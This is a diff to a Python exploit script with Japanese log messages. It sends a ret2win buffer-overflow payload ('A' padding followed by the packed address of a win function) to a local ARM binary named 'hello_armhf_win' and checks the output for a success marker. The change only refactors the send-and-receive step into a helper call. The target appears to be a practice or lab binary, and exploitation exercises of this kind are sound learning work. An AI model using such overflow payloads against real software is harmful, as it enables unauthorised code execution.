@@ -23,12 +23,10 @@ def run() -> bool:
     log.info(f"win = {win:#x}（-marm なので Thumb ビット無し）")
 
     for attempt in range(1, 4):
-        io = spawn("hello_armhf_win")
-        io.send(flat_arch(b"A" * OFF_PC, p32(win)))
-        io.shutdown("send")
-        out = io.recvall(timeout=8)
-        rc = io.poll()
-        io.close()
+        out, rc = send_and_collect(
+            spawn("hello_armhf_win"), flat_arch(b"A" * OFF_PC, p32(win)),
+            timeout=8.0, decode=False, block=False, send_raw=True,
+        )
         if MARKER in out:
             log.success(f"ret2win 成功（{attempt} 回目、戻り先を {win:#x} に）")
             print(MARKER.decode())
